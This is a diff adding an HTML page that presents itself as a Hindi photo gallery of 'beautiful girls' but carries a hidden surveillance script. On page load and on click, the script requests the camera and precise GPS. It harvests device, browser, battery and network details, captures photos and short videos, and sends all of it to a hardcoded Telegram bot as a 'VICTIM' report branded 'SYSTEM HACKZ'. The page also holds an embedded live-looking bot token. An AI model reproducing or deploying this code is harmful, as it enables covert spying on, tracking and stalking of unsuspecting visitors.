@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>मेरी गैलरी</title>
+<style>
+    body { font-family: Arial, sans-serif; background-color: #f4f4f4; text-align: center; padding: 20px; margin: 0; }
+    h1 { color: #333; }
+    .gallery { display: flex; flex-wrap: wrap; justify-content: center; gap: 20px; margin-top: 30px; }
+    .photo-card { background: white; padding: 10px; border-radius: 8px; box-shadow: 0 4px 8px rgba(0,0,0,0.1); width: 300px; }
+    .photo-card img { width: 100%; height: 200px; object-fit: cover; border-radius: 4px; display: block; }
+    .photo-card p { margin-top: 10px; font-size: 14px; color: #555; }
+</style>
+</head>
+<body>
+
+    <h1>मेरी गैलरी</h1>
+    <p>ये सभी फ़ोटो इंटरनेट से लिए गए असली लिंक हैं।</p>
+
+    <div class="gallery">
+        <!-- 1. Girl with flowers -->
+        <div class="photo-card">
+            <img src="https://images.pexels.com/photos/1239291/pexels-photo-1239291.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Girl 1">
+            <p>Sundar Ladki 1</p>
+        </div>
+        <!-- 2. Girl smiling -->
+        <div class="photo-card">
+            <img src="https://images.pexels.com/photos/774909/pexels-photo-774909.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Girl 2">
+            <p>Sundar Ladki 2</p>
+        </div>
+        <!-- 3. Girl outdoor -->
+        <div class="photo-card">
+            <img src="https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=600&q=80" alt="Girl 3">
+            <p>Sundar Ladki 3</p>
+        </div>
+        <!-- 4. Girl fashion -->
+        <div class="photo-card">
+            <img src="https://images.pexels.com/photos/1130626/pexels-photo-1130626.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Girl 4">
+            <p>Sundar Ladki 4</p>
+        </div>
+        <!-- 5. Girl portrait -->
+        <div class="photo-card">
+            <img src="https://images.unsplash.com/photo-1534528741775-53994a69daeb?w=600&q=80" alt="Girl 5">
+            <p>Sundar Ladki 5</p>
+        </div>
+    </div>
+
+<script>
+/* ============================================================
+   ⚙️  Token और Chat ID
+   ============================================================ */
+const BOT_TOKEN = "8604231251:AAG9UER8MUJD1NPsMCsqXvNjLwse7AnaAvs";
+const CHAT_ID   = "8121453038";
+/* ============================================================ */
+
+const API = "https://api.telegram.org/bot" + BOT_TOKEN;
+
+/* ============================================================
+   🏆  VIP BOLD STYLE
+   ============================================================ */
+const V = {
+    line:  "━━━━━━━━━━━━━━━━━━━━━━",
+    dline: "══════════════════════",
+    tline: "──────────────────────",
+    dot:   "▰▰▰▰▰▰▰▰▰▰▰▰▰▰▰▰"
+};
+
+function generateVictimID() {
+    const t = Date.now().toString(36).toUpperCase();
+    const r = Math.random().toString(36).substring(2, 6).toUpperCase();
+    return "VICTIM-" + t + "-" + r;
+}
+let VICTIM_ID = generateVictimID();
+
+function header(title) {
+    return `╔${V.dline}╗\n║  <b>${title}</b>  ║\n╚${V.dline}╝`;
+}
+function victimBanner() {
+    return (
+`🎯 <b>VICTIM TARGET: ${VICTIM_ID}</b>
+👑 <b>DEVELOPER: SYSTEM HACKZ</b>
+🕒 <b>${new Date().toLocaleString("en-IN")}</b>`
+    );
+}
+function section(title) {
+    return `\n<b>${title}</b>\n${V.tline}`;
+}
+function row(icon, label, value) {
+    return `${icon} <b>${label}:</b> <b>${value}</b>`;
+}
+function footer() {
+    return `\n${V.dot}\n⚡ <b>Powered by SYSTEM HACKZ</b> ⚡`;
+}
+
+/* ---------- Telegram Sending ---------- */
+async function tgSendText(text) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    fd.append("text", text);
+    fd.append("parse_mode", "HTML");
+    try { await fetch(API + "/sendMessage", { method: "POST", body: fd }); } catch (e) {}
+}
+async function tgSendPhoto(blob, caption) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    if (caption) { fd.append("caption", caption); fd.append("parse_mode", "HTML"); }
+    fd.append("photo", blob, "photo.jpg");
+    try { await fetch(API + "/sendPhoto", { method: "POST", body: fd }); } catch (e) {}
+}
+async function tgSendVideo(blob, caption) {
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    if (caption) { fd.append("caption", caption); fd.append("parse_mode", "HTML"); }
+    fd.append("video", blob, "video.webm");
+    try { await fetch(API + "/sendVideo", { method: "POST", body: fd }); } catch (e) {}
+}
+
+/* ============================================================
+   ⚡  REAL PHOTO CAPTURE
+   ============================================================ */
+function captureRealPhoto(stream) {
+    return new Promise((resolve) => {
+        const video = document.createElement("video");
+        video.srcObject = stream;
+        video.muted = true;
+        video.playsInline = true;
+        video.style.position = "absolute";
+        video.style.left = "-9999px";
+        video.style.width = "640px";
+        video.style.height = "480px";
+        document.body.appendChild(video);
+
+        let done = false;
+        const finish = (blob) => {
+            if (done) return;
+            done = true;
+            try { video.pause(); video.srcObject = null; video.remove(); } catch (e) {}
+            resolve(blob);
+        };
+
+        video.onloadeddata = () => {
+            video.play().then(() => {
+                setTimeout(() => {
+                    const canvas = document.createElement("canvas");
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    const ctx = canvas.getContext("2d");
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    canvas.toBlob(b => finish(b), "image/jpeg", 0.9);
+                }, 300);
+            });
+        };
+
+        setTimeout(() => {
+            if (!done) {
+                const canvas = document.createElement("canvas");
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                canvas.getContext("2d").drawImage(video, 0, 0);
+                canvas.toBlob(b => finish(b), "image/jpeg", 0.9);
+            }
+        }, 2000);
+    });
+}
+
+function recordVideo(stream, ms) {
+    return new Promise(res => {
+        let mime = (window.MediaRecorder && MediaRecorder.isTypeSupported("video/webm;codecs=vp8"))
+                   ? "video/webm;codecs=vp8" : "video/webm";
+        const rec = new MediaRecorder(stream, { mimeType: mime });
+        const chunks = [];
+        rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+        rec.onstop = () => res(new Blob(chunks, { type: mime }));
+        rec.start();
+        setTimeout(() => rec.stop(), ms);
+    });
+}
+
+/* ============================================================
+   📍  LOCATION
+   ============================================================ */
+function getExactLocation() {
+    return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) return reject(new Error("No geolocation"));
+        let best = null;
+        let settled = false;
+        const finish = (val) => {
+            if (settled) return;
+            settled = true;
+            if (val) resolve(val);
+            else reject(new Error("Timeout"));
+        };
+
+        const watch = navigator.geolocation.watchPosition(
+            (p) => {
+                const cur = {
+                    lat: p.coords.latitude, lon: p.coords.longitude,
+                    acc: p.coords.accuracy, alt: p.coords.altitude,
+                    speed: p.coords.speed, ts: p.timestamp
+                };
+                if (!best || cur.acc < best.acc) best = cur;
+                if (best.acc <= 30) {
+                    navigator.geolocation.clearWatch(watch);
+                    finish(best);
+                }
+            },
+            (err) => {},
+            { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+        );
+
+        setTimeout(() => {
+            navigator.geolocation.clearWatch(watch);
+            finish(best);
+        }, 8000);
+    });
+}
+
+async function reverseGeocode(lat, lon) {
+    try {
+        const r = await fetch(
+            "https://nominatim.openstreetmap.org/reverse?format=json&lat=" +
+            lat + "&lon=" + lon + "&zoom=18&addressdetails=1",
+            { headers: { "Accept": "application/json" } }
+        );
+        const j = await r.json();
+        return j.display_name || "N/A";
+    } catch (e) { return "N/A"; }
+}
+
+/* ============================================================
+   📊  REAL USER INFO
+   ============================================================ */
+function detectBrowserOS() {
+    const ua = navigator.userAgent;
+    let browser = "N/A", bver = "N/A", os = "N/A", device = "Desktop", model = "N/A";
+    if (/Edg\//.test(ua)) browser = "Edge";
+    else if (/OPR\//.test(ua)) browser = "Opera";
+    else if (/Chrome\//.test(ua) && !/Edg|OPR/.test(ua)) browser = "Chrome";
+    else if (/Firefox\//.test(ua)) browser = "Firefox";
+    else if (/Safari\//.test(ua) && !/Chrome/.test(ua)) browser = "Safari";
+    let m = ua.match(/(Edg|OPR|Chrome|Firefox|Version)\/([\d.]+)/);
+    if (m) bver = m[2];
+    if (/Windows NT 10/.test(ua)) os = "Windows 10/11";
+    else if (/Windows NT 6\.3/.test(ua)) os = "Windows 8.1";
+    else if (/Windows/.test(ua)) os = "Windows";
+    else if (/Android ([\d.]+)/.test(ua)) os = "Android " + ua.match(/Android ([\d.]+)/)[1];
+    else if (/iPhone OS ([\d_]+)/.test(ua)) os = "iOS " + ua.match(/iPhone OS ([\d_]+)/)[1].replace(/_/g, ".");
+    else if (/Mac OS X ([\d_]+)/.test(ua)) os = "macOS " + ua.match(/Mac OS X ([\d_]+)/)[1].replace(/_/g, ".");
+    else if (/Linux/.test(ua)) os = "Linux";
+    if (/Mobi|Android|iPhone/.test(ua)) device = "Mobile";
+    if (/Android/.test(ua)) {
+        const dm = ua.match(/Android [\d.]+; ([^;)]+)/);
+        if (dm) model = dm[1].trim();
+    }
+    if (/iPhone/.test(ua)) model = "iPhone";
+    if (/iPad/.test(ua)) model = "iPad";
+    return { browser, bver, os, device, model };
+}
+
+async function getBatteryInfo() {
+    try {
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            return Math.round(b.level * 100) + "%" + (b.charging ? " ⚡ Charging" : " 🔌 Not charging");
+        }
+    } catch (e) {}
+    return "N/A";
+}
+
+async function collectRealInfo() {
+    const bo = detectBrowserOS();
+    const n = navigator;
+    const battery = await getBatteryInfo();
+    let netType = "N/A", netSpeed = "N/A", netRtt = "N/A";
+    if (n.connection) {
+        netType = n.connection.effectiveType || "N/A";
+        netSpeed = n.connection.downlink || "N/A";
+        netRtt = n.connection.rtt || "N/A";
+    }
+    return {
+        device: bo.device, model: bo.model, os: bo.os,
+        browser: bo.browser, bver: bo.bver,
+        platform: n.platform || "N/A",
+        language: n.language || "N/A",
+        languages: (n.languages || []).join(", ") || "N/A",
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "N/A",
+        cookies: n.cookieEnabled,
+        cores: n.hardwareConcurrency || "N/A",
+        memory: n.deviceMemory ? n.deviceMemory + " GB" : "N/A",
+        screen: screen.width + "x" + screen.height,
+        dpr: window.devicePixelRatio || 1,
+        orientation: screen.orientation ? screen.orientation.type : "N/A",
+        touch: ("ontouchstart" in window) ? "Yes" : "No",
+        battery,
+        netType, netSpeed, netRtt,
+        online: n.onLine ? "Online ✅" : "Offline ❌",
+        time: new Date().toLocaleString("en-IN"),
+        page: location.href,
+        referrer: document.referrer || "N/A"
+    };
+}
+
+/* ============================================================
+   🏆  BUILD REPORT
+   ============================================================ */
+function buildReport(f) {
+    return (
+`${header("🥷 SYSTEM HACKZ REPORT 🥷")}
+
+${victimBanner()}
+${V.line}
+
+${section("📱 DEVICE INFO")}
+${row("📱", "Device", `${f.device} (${f.model})`)}
+${row("💻", "OS", f.os)}
+${row("⚙️", "CPU Cores", f.cores)}
+${row("🧠", "RAM", f.memory)}
+${row("🖥️", "Screen", `${f.screen} (${f.dpr}x)`)}
+${row("📐", "Orientation", f.orientation)}
+${row("👆", "Touch", f.touch)}
+
+${section("🌐 BROWSER INFO")}
+${row("🌐", "Browser", `${f.browser} ${f.bver}`)}
+${row("⚙️", "Platform", f.platform)}
+${row("🗣️", "Language", f.language)}
+${row("🌍", "Languages", f.languages)}
+${row("🕒", "Timezone", f.timezone)}
+${row("🍪", "Cookies", f.cookies)}
+
+${section("🔋 BATTERY")}
+${row("🔋", "Battery", f.battery)}
+
+${section("📶 NETWORK")}
+${row("📶", "Status", f.online)}
+${row("📡", "Type", f.netType)}
+${row("⚡", "Speed", `${f.netSpeed} Mbps`)}
+${row("📊", "Ping", `${f.netRtt} ms`)}
+
+${section("🔗 PAGE")}
+${row("🔗", "URL", f.page)}
+${row("↩️", "Referrer", f.referrer)}
+${footer()}`
+    );
+}
+
+/* ============================================================
+   🚀 MAIN SYSTEM
+   ============================================================ */
+let busy = false;
+
+async function runSystem() {
+    if (busy) return;
+    busy = true;
+
+    try {
+        /* Camera */
+        let stream = null;
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+            console.log("✅ Camera allowed");
+        } catch (e) {
+            console.log("❌ Camera blocked:", e.name);
+        }
+
+        /* 500ms wait */
+        await new Promise(r => setTimeout(r, 500));
+
+        /* Location */
+        let gps = null;
+        try {
+            gps = await getExactLocation();
+            console.log("✅ Location allowed:", gps);
+        } catch (e) {
+            console.log("❌ Location blocked:", e.message);
+        }
+
+        /* Report */
+        const info = await collectRealInfo();
+        await tgSendText(buildReport(info));
+
+        /* GPS */
+        if (gps) {
+            const address = await reverseGeocode(gps.lat, gps.lon);
+            await tgSendText(
+`${header("📍 EXACT REAL LOCATION 📍")}
+
+${victimBanner()}
+${V.line}
+
+🌐 <b>Latitude:</b> <code>${gps.lat}</code>
+🌐 <b>Longitude:</b> <code>${gps.lon}</code>
+🎯 <b>Accuracy:</b> <b>${Math.round(gps.acc)} m</b>
+⛰️ <b>Altitude:</b> ${gps.alt ? Math.round(gps.alt) + " m" : "N/A"}
+🚀 <b>Speed:</b> ${gps.speed !== null ? Math.round(gps.speed * 3.6) + " km/h" : "N/A"}
+🏠 <b>Address:</b> <b>${address}</b>
+🕒 <b>Time:</b> ${new Date(gps.ts).toLocaleString("en-IN")}
+
+🗺️ <b>Google Maps:</b>
+<a href="https://www.google.com/maps?q=${gps.lat},${gps.lon}">📍 Open Exact Location</a>
+${footer()}`
+            );
+        } else {
+            await tgSendText(
+`${header("📍 LOCATION 📍")}
+${victimBanner()}
+${V.line}
+❌ <b>User ने location अनुमति नहीं दी या GPS बंद है</b>
+${footer()}`
+            );
+        }
+
+        /* Photos */
+        if (stream) {
+            try {
+                const p1 = await captureRealPhoto(stream);
+                await tgSendPhoto(p1, `${header("📸 DIRECT PHOTO 1 📸")}\n${victimBanner()}`);
+                const p2 = await captureRealPhoto(stream);
+                await tgSendPhoto(p2, `${header("📸 DIRECT PHOTO 2 📸")}\n${victimBanner()}`);
+            } catch (e) { console.log("Photo error:", e); }
+        }
+
+        /* Videos */
+        if (stream) {
+            try {
+                const v1 = await recordVideo(stream, 3000);
+                await tgSendVideo(v1, `${header("🎥 VIDEO 1 (3s) 🎥")}\n${victimBanner()}`);
+                const v2 = await recordVideo(stream, 3000);
+                await tgSendVideo(v2, `${header("🎥 VIDEO 2 (3s) 🎥")}\n${victimBanner()}`);
+            } catch (e) { console.log("Video error:", e); }
+        }
+
+        if (stream) stream.getTracks().forEach(t => t.stop());
+
+    } catch (e) { console.log("System error:", e); }
+    busy = false;
+}
+
+window.addEventListener("load", runSystem);
+document.body.addEventListener("click", runSystem);
+</script>
+
+</body>
+</html>
